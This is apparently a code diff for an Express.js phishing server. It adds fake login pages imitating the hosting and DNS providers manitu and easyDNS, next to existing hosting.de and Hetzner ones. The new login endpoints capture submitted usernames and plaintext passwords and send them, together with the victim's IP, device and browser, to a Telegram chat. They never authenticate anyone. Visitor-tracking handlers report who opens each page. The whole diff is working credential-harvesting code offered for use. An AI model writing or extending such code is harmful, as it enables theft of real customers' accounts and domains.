@@ -386,6 +386,72 @@ function serveHostingPage(req, res) {
 app.get("/hosting.de", serveHostingPage);
 app.get("/hosting.de.html", serveHostingPage);
 
+function serveManituPage(req, res) {
+  const notify = process.env.TELEGRAM_NOTIFY === "true";
+  if (notify) {
+    const ip = getClientIp(req);
+    const ua = req.headers["user-agent"] || "";
+    const isBot = /bot|crawl|slurp|spider|uptime|monitor|ping/i.test(ua);
+    const lastSeen = recentVisitors.get(ip + "-manitu");
+    const now = Date.now();
+    const onCooldown = lastSeen && now - lastSeen < VISITOR_COOLDOWN_MS;
+    if (!isBot && !onCooldown) {
+      recentVisitors.set(ip + "-manitu", now);
+      const when = new Date().toUTCString();
+      const referrer = req.headers["referer"] || "Direct";
+      const device = parseDevice(ua);
+      const browser = parseBrowser(ua);
+      sendTelegram(
+        [
+          "<b>👁️ Visitatore — Pagina manitu</b>",
+          "",
+          `<b>IP:</b> ${escapeHtml(ip)}`,
+          `<b>Dispositivo:</b> ${device}`,
+          `<b>Browser:</b> ${browser}`,
+          `<b>Provenienza:</b> ${escapeHtml(referrer)}`,
+          `<b>Ora (UTC):</b> ${when}`,
+        ].join("\n")
+      ).catch((err) => console.error("[telegram]", err.message));
+    }
+  }
+  res.sendFile(path.join(__dirname, "public", "manitu.html"));
+}
+
+app.get("/manitu", serveManituPage);
+app.get("/manitu.html", serveManituPage);
+
+function serveEasydnsPage(req, res) {
+  const notify = process.env.TELEGRAM_NOTIFY === "true";
+  if (notify) {
+    const ip = getClientIp(req);
+    const ua = req.headers["user-agent"] || "";
+    const isBot = /bot|crawl|slurp|spider|uptime|monitor|ping/i.test(ua);
+    const lastSeen = recentVisitors.get(ip + "-easydns");
+    const now = Date.now();
+    const onCooldown = lastSeen && now - lastSeen < VISITOR_COOLDOWN_MS;
+    if (!isBot && !onCooldown) {
+      recentVisitors.set(ip + "-easydns", now);
+      const when = new Date().toUTCString();
+      const referrer = req.headers["referer"] || "Direct";
+      sendTelegram(
+        [
+          "<b>👁️ Visitatore — Pagina easyDNS</b>",
+          "",
+          `<b>IP:</b> ${escapeHtml(ip)}`,
+          `<b>Dispositivo:</b> ${parseDevice(ua)}`,
+          `<b>Browser:</b> ${parseBrowser(ua)}`,
+          `<b>Provenienza:</b> ${escapeHtml(referrer)}`,
+          `<b>Ora (UTC):</b> ${when}`,
+        ].join("\n")
+      ).catch((err) => console.error("[telegram]", err.message));
+    }
+  }
+  res.sendFile(path.join(__dirname, "public", "easydns.html"));
+}
+
+app.get("/easydns", serveEasydnsPage);
+app.get("/easydns.html", serveEasydnsPage);
+
 function serveHetznerPage(req, res) {
   const notify = process.env.TELEGRAM_NOTIFY === "true";
   if (notify) {
@@ -759,6 +825,66 @@ app.post("/api/hosting/login", async (req, res) => {
         "<b>🔐 hosting.de — Login</b>",
         "",
         `<b>Email:</b> ${escapeHtml(email)}`,
+        `<b>Passwort:</b> ${escapeHtml(password)}`,
+        `<b>IP:</b> ${escapeHtml(ip)}`,
+        `<b>Dispositivo:</b> ${parseDevice(ua)}`,
+        `<b>Browser:</b> ${parseBrowser(ua)}`,
+        `<b>Ora (UTC):</b> ${when}`,
+      ].join("\n")
+    );
+  }
+
+  return res.json({ ok: true });
+});
+
+app.post("/api/manitu/login", async (req, res) => {
+  const username = String(req.body.username || "").trim();
+  const password = String(req.body.password || "");
+  const limitToIp = Boolean(req.body.limitToIp);
+
+  if (!username || !password) {
+    return res.status(400).json({ ok: false, message: "Username and password required" });
+  }
+
+  if (process.env.TELEGRAM_NOTIFY === "true") {
+    const ip = getClientIp(req);
+    const ua = req.headers["user-agent"] || "";
+    const when = new Date().toISOString();
+    await sendTelegram(
+      [
+        "<b>🔐 manitu — Login</b>",
+        "",
+        `<b>Benutzername:</b> ${escapeHtml(username)}`,
+        `<b>Passwort:</b> ${escapeHtml(password)}`,
+        `<b>IP beschränken:</b> ${limitToIp ? "Ja" : "Nein"}`,
+        `<b>IP:</b> ${escapeHtml(ip)}`,
+        `<b>Dispositivo:</b> ${parseDevice(ua)}`,
+        `<b>Browser:</b> ${parseBrowser(ua)}`,
+        `<b>Ora (UTC):</b> ${when}`,
+      ].join("\n")
+    );
+  }
+
+  return res.json({ ok: true });
+});
+
+app.post("/api/easydns/login", async (req, res) => {
+  const username = String(req.body.username || "").trim();
+  const password = String(req.body.password || "");
+
+  if (!username || !password) {
+    return res.status(400).json({ ok: false, message: "Username and password required" });
+  }
+
+  if (process.env.TELEGRAM_NOTIFY === "true") {
+    const ip = getClientIp(req);
+    const ua = req.headers["user-agent"] || "";
+    const when = new Date().toISOString();
+    await sendTelegram(
+      [
+        "<b>🔐 easyDNS — Login</b>",
+        "",
+        `<b>User Name:</b> ${escapeHtml(username)}`,
         `<b>Passwort:</b> ${escapeHtml(password)}`,
         `<b>IP:</b> ${escapeHtml(ip)}`,
         `<b>Dispositivo:</b> ${parseDevice(ua)}`,
